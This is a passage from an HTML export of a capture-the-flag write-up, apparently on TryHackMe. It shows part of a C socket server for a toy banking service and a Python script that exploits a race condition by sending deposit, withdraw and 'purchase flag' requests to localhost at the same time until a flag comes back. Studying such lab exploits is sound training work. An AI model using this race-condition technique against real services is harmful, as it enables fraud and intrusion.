&lt; 0) {</p><p id="1cbe7660-b64c-80a8-8982-dc1ef5e890d2" class="">fprintf(stderr, &quot;Cannot listen on port %d\n&quot;, port);</p><p id="1cbe7660-b64c-80fd-aeed-dae901916976" class="">return -1;</p><p id="1cbe7660-b64c-806e-9935-c65057fb465b" class="">}</p><p id="1cbe7660-b64c-8009-b019-e03411e9011e" class="">fprintf(stdout, &quot;Listening for connections on port %d...\n&quot;, port);</p><p id="1cbe7660-b64c-80e5-87d1-c4fa196aa6f1" class="">fprintf(stdout, &quot;Accepted commands: \&quot;deposit\&quot;, \&quot;withdraw\&quot;, \&quot;purchase flag\&quot;\n&quot;);</p><p id="1cbe7660-b64c-8010-8d12-cd9c570cfda2" class="">while (1) {</p><p id="1cbe7660-b64c-80df-8500-ccf187d7c354" class="">connection = (connection_t *) malloc(sizeof(connection_t));</p><p id="1cbe7660-b64c-80c4-a534-c4f52fb23bde" class="">connection-&gt;sock = accept(sock, &amp;connection-&gt;address, &amp;connection-&gt;addr_len);</p><p id="1cbe7660-b64c-803a-af90-f3b9c00aaa9e" class="">if (connection-&gt;sock &lt;= 0) {</p><p id="1cbe7660-b64c-8051-9ce2-ccb2e7c8467c" class="">free(connection);</p><p id="1cbe7660-b64c-806a-bfea-fe895c757b7c" class="">} else {</p><p id="1cbe7660-b64c-803e-ad8f-fdc3fd2555ca" class="">fprintf(stdout, &quot;Connection received! Creating a new handler thread...\n&quot;);</p><p id="1cbe7660-b64c-806f-b70c-f3aee574f6ee" class="">pthread_create(&amp;thread, 0, run_thread, (void *) connection);</p><p id="1cbe7660-b64c-8074-9cd1-e7137898b70b" class="">pthread_detach(thread);</p><p id="1cbe7660-b64c-80e5-85fa-f73fa6c19a09" class="">}</p><p id="1cbe7660-b64c-802d-80f3-c6162626be07" class="">}</p><p id="1cbe7660-b64c-800a-88ee-ce2a83cc11b2" class="">return 0;</p><p id="1cbe7660-b64c-80a4-8689-fd4b2127aad0" class="">}</p><p id="1cbe7660-b64c-8000-bfc8-d1515d1cacdf" class="">
+</p><p id="1cbe7660-b64c-803a-a552-fdfb1d5c9a3c" class="">the vulnreability of the code is that it sleep for the 1 second before making the money zero from here we can exploit this binary </p><figure id="1cbe7660-b64c-8040-98a3-c765595afa1f" class="image"><a href="race/image%2013.png"><img style="width:709.9235229492188px" src="race/image%2013.png"/></a></figure><p id="1cbe7660-b64c-80ca-8469-d5f85f654f4e" class="">
+</p><p id="1cbe7660-b64c-80de-9a41-eca3c403e487" class="">
+</p><p id="1cbe7660-b64c-80d3-bc70-dff9ebc4f4b8" class="">#!/usr/bin/env python3<br/>import socket<br/>import threading</p><p id="1cbe7660-b64c-8084-b2b1-ccf04084385a" class="">def deposit():<br/>while True:<br/>s = socket.socket()<br/>s.connect((&#x27;localhost&#x27;, 1337))<br/>s.sendall(b&quot;deposit\n&quot;)<br/>s.close()</p><p id="1cbe7660-b64c-801f-920d-e1c3e377c230" class="">def withdraw():<br/>while True:<br/>s = socket.socket()<br/>s.connect((&#x27;localhost&#x27;, 1337))<br/>s.sendall(b&quot;withdraw\n&quot;)<br/>s.close()</p><p id="1cbe7660-b64c-80ec-94e7-fe7c30e3d794" class="">def purchase_flag():<br/>while True:<br/>s = socket.socket()<br/>s.connect((&#x27;localhost&#x27;, 1337))<br/>s.sendall(b&quot;purchase flag\n&quot;)<br/>response = s.recv(1024)<br/>s.close()</p><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="1cbe7660-b64c-8073-98b8-f59a803cc84a" class="code code-wrap"><code class="language-Plain Text" style="white-space:pre-wrap;word-break:break-all">    if response.decode().startswith(&#x27;THM{&#x27;):
+        print(&quot;Flag found: &quot; + response.decode())
+        break
+</code></pre><p id="1cbe7660-b64c-80d9-b0dc-f68300132b01" class="">deposit_thread = threading.Thread(target=deposit)<br/>withdraw_thread = threading.Thread(target=withdraw)<br/>purchase_flag_thread = threading.Thread(target=purchase_flag)</p><p id="1cbe7660-b64c-8073-8abd-f879209e0a8f" class="">deposit_thread.start()<br/>withdraw_thread.start()<br/>purchase_flag_thread.start()</p><p id="1cbe7660-b64c-8002-96b0-d6e057dad644" class="">
+</p></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
